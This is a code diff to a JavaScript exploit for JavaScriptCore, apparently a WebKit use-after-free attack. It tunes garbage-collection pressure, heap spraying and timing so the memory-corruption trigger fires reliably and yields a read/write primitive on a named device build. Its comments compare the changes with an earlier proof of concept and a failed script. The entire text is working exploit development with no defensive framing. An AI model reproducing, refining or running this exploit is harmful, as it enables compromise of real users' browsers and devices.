@@ -18,14 +18,23 @@
   var ftoi = function (f) { d[0] = f; return u[0]; };
   var OFF = 0x0002000000000000n;
   var HDR = 0x07n | (0x2Bn << 40n) | (1n << 56n);
-  var BUDGET = 1200, t0 = Date.now(), rounds = 0;
+  // BUDGET used to be 1200 ms measured from t0 (script start) while the warmup
+  // alone costs ~8.2 s on 24A5380h - so the hunt was already out of budget
+  // before its first round (rounds=1, budgetReached=true).  Measure the hunt
+  // budget from the moment the hunt starts and give it room to work.
+  var HUNT_BUDGET = 90000;
+  var t0 = Date.now(), rounds = 0, tHunt = 0;
   var arr, arr_index, W = null, HA, gap, changeArr, holder, scribble;
 
   function foo(flag, k, allocCount) {
     let A = { p0: 0x41414141, p1: 1.1, p2: 2.2 };
     arr[arr_index] = A; let forGC = [];
     let a = new Date(1111); a[0] = 1.1;
-    for (let j = 0; j < allocCount; ++j) forGC.push(new ArrayBuffer(0x800000));
+    // 1 MB units, as the PoC tuned them: at 8 MB the allocation counter overshoots
+    // JSC's collection threshold in huge steps and pins whatever has not been
+    // reclaimed (the PoC measured 597-776 MB peak and lost 17 of 20 runs).
+    // unified.js used 0x800000 here for 10000 rounds and the trigger never fired.
+    for (let j = 0; j < allocCount; ++j) forGC.push(new ArrayBuffer(0x100000));
     A.p2 = forGC;
     let b = { p0: 0x42424242, p1: 1.1 };
     let f; f = b; if (flag) { f = 1.1; }
@@ -34,6 +43,10 @@
     b.p0 = v; b.p1 = a;
   }
   function rec(n) { if (n === 0) return; n = n | 0; rec(n - 1); }
+  // The PoC drives the GC with an 800-frame recursion wrapped in try/catch, NOT
+  // a 2000-frame one.  A RangeError here must never abort the run.
+  function safeRec() { try { rec(800); } catch (e) { } }
+  var reclaimed = [];    // the sprayed arrays are KEPT alive, as in the PoC
 
   guard('carrier', function () {
     arr = new Array(0x400000).fill(1.1);
@@ -42,33 +55,43 @@
 
   aveStep('init: carrier allocated, warming up the JIT (the one-time slow phase)');
   guard('warmup', function () {
+    // exactly the PoC's acquireRW() prologue: two triggerUAF calls, 1000 cheap
+    // ones, then twenty 800-frame GC recursions (each in a try/catch, so a
+    // RangeError can never abort the run).
     foo(true, 1, 1); foo(false, 1, 1);
     for (let i = 0; i < 1000; ++i) foo(false, 0, 0);
-    for (let i = 0; i < 10000; i++) rec(i);      // GC pressure; RangeError tolerated
+    for (let i = 0; i < 20; ++i) safeRec();
   });
   out.exp.warmupMs = Date.now() - t0;
   aveStep('warmup done in ' + out.exp.warmupMs + 'ms, starting the trigger hunt');
 
   guard('hunt', function () {
+    tHunt = Date.now();
     for (let k = 0; k < 10000 && !W; ++k) {
       rounds = k + 1;
-      var kk = (k < 30) ? 10 : 2;
-      foo(false, kk, k % 5 + 1);
-      rec(2000);
+      // The PoC's per-round dynamics: foo() with the full inner loop (JIT warmup +
+      // the OSR'd function that mispredicts), an 800-frame GC recursion, 3 small
+      // buffers, then a 64-array reclaim spray.
+      foo(false, 10, k % 5 + 1);
+      safeRec();
       for (let i = 0; i < 3; ++i) new ArrayBuffer(0x4000);
       let fr = arr[arr_index].p1.p1;
       let noCow = 13.37;
-      for (let i = 0; i < 16; ++i) {
+      // The PoC sprays 64 arrays per round and KEEPS them (reclaimed) so the cell
+      // it targets stays occupied by our memory -- dropping them lets anything
+      // reuse it.  unified.js sprayed 16 and dropped them, and never fired.
+      for (let i = 0; i < 64; ++i) {
         let c = [13.37, 2.2, 3.3, 4.4, noCow];
-        if (fr[0] === 13.37) { W = { freed: fr, boxed: c, round: k }; break; }
+        reclaimed.push(c);
+        try { if (fr[0] === 13.37) { W = { freed: fr, boxed: c, round: k }; break; } } catch (e) { }
       }
       if (k % 25 === 24) aveStep('hunt round=' + rounds +
-                                  ' elapsed=' + (Date.now() - t0) + 'ms trigger=no');
-      if (Date.now() - t0 > BUDGET) { out.exp.budgetReached = true; break; }
+                                  ' elapsed=' + (Date.now() - tHunt) + 'ms trigger=no');
+      if (Date.now() - tHunt > HUNT_BUDGET) { out.exp.budgetReached = true; break; }
     }
   });
   out.exp.rounds = rounds;
-  out.exp.huntMs = Date.now() - t0;
+  out.exp.huntMs = Date.now() - tHunt;
   aveStep('hunt finished: rounds=' + rounds + ' in ' + out.exp.huntMs +
           'ms, trigger=' + (W ? 'FIRED at round ' + W.round : 'no'));
 
